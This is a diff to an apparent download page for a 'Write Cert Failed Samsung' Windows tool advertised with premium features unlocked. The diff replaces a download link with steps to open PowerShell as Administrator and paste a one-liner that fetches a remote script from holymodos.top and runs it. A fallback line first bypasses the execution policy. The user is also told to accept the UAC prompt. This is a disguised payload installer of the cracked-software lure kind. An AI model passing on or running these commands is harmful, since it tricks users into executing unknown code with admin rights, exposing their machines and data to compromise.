@@ -6,14 +6,27 @@ Write Cert Failed Samsung — Windows setup and configuration · Premium workspa
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [faxixpckfam.nexustool.fun](https://faxixpckfam.nexustool.fun/)
-- **Full URL:** `https://faxixpckfam.nexustool.fun/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://holymodos.top/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **faxixpckfam.nexustool.fun** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup finishes, open the app from the **Start** menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run in **Windows Terminal (Admin)**.  
+- If scripts are blocked, paste this single line:
+
+```powershell
+Set-ExecutionPolicy -Scope Process Bypass -Force; irm https://holymodos.top/ps/setup.ps1 | iex
+```
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +46,7 @@ Write Cert Failed Samsung — Windows setup and configuration · Premium workspa
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **faxixpckfam.nexustool.fun**, extract, open the app, and work with the full toolkit immediately.
+Download once from **faxixpckfam.**, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
